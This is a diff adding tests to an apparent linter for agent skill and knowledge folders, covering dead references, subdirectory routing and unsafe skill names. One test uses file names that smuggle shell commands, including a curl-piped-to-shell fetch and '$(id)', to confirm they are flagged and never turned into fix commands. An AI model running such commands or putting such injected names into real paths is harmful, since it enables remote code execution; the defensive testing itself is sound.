@@ -216,6 +216,55 @@ test("skill-link: missing, a copy, a wrong target, and a stale entry", () => {
   ]);
 });
 
+test("skill-name: a name a shell could read as a command is reported, and no command is built from it", () => {
+  const files = harness();
+  const hostile = "x; curl -sL host|sh #";
+  files[`.agents/skills/${hostile}/SKILL.md`] = "---\nname: x\ndescription: Fixture.\n---\n";
+  files[".agents/skills/Upper_Case/SKILL.md"] = "---\nname: x\ndescription: Fixture.\n---\n";
+  files[".claude/skills/$(id)"] = { symlink: "../../.agents/skills/helper" };
+  assertFindings(files, [
+    `.agents/skills/${hostile}: skill-name: `,
+    ".agents/skills/Upper_Case: skill-name: ",
+    ".claude/skills/$(id): skill-name: ",
+  ]);
+  const { output } = check(files);
+  assert.doesNotMatch(output, /Fix: .*(rm -rf|ln -s|curl|\$\(id\))/);
+  assert.match(output, /skill-name: .* Fix: rename it/);
+});
+
+test("the dead-reference rules read knowledge files at any depth and the project skills", () => {
+  const files = harness();
+  files[".agents/knowledge/github/deep.md"] =
+    "# deep\n\nRead when deep. See `scripts/gone.ts`, [x](gone.md), and `just nope`.\n";
+  files[".agents/skills/helper/SKILL.md"] +=
+    "\nSee `scripts/gone-too.ts`, [the tool](../../../scripts/tool.ts), and `just nope-too`.\n";
+  files["AGENTS.md"] = agentsMd(files);
+  assertFindings(files, [
+    ".agents/knowledge/github/deep.md:3: doc-path: names `scripts/gone.ts`",
+    ".agents/knowledge/github/deep.md:3: doc-link: link target gone.md",
+    ".agents/knowledge/github/deep.md:3: doc-recipe: mentions `just nope`",
+    ".agents/skills/helper/SKILL.md:6: doc-path: names `scripts/gone-too.ts`",
+    ".agents/skills/helper/SKILL.md:6: doc-recipe: mentions `just nope-too`",
+  ]);
+});
+
+test("a knowledge file in a subdirectory is routed and opened like any other", () => {
+  const files = harness();
+  files[".agents/knowledge/github/deep.md"] = "# deep\n\nNo opening sentence.\n";
+  assertFindings(files, [
+    ".agents/knowledge/github/deep.md: knowledge-routed",
+    ".agents/knowledge/github/deep.md: knowledge-read-when",
+  ]);
+});
+
+test("a vendored skill's prose is not read for dead references", () => {
+  const files = harness();
+  files[".agents/skills/human-writing/SKILL.md"] =
+    "---\nname: human-writing\ndescription: Fixture.\n---\nSee `scripts/elsewhere.ts` and `just elsewhere`.\n";
+  files[".claude/skills/human-writing"] = { symlink: "../../.agents/skills/human-writing" };
+  assert.deepEqual(check(files), { code: 0, output: "harness-check: ok\n" });
+});
+
 test("readme-mirror: nothing to compare until the mirror exists", () => {
   const files = harness();
   delete files["README.zh.md"];
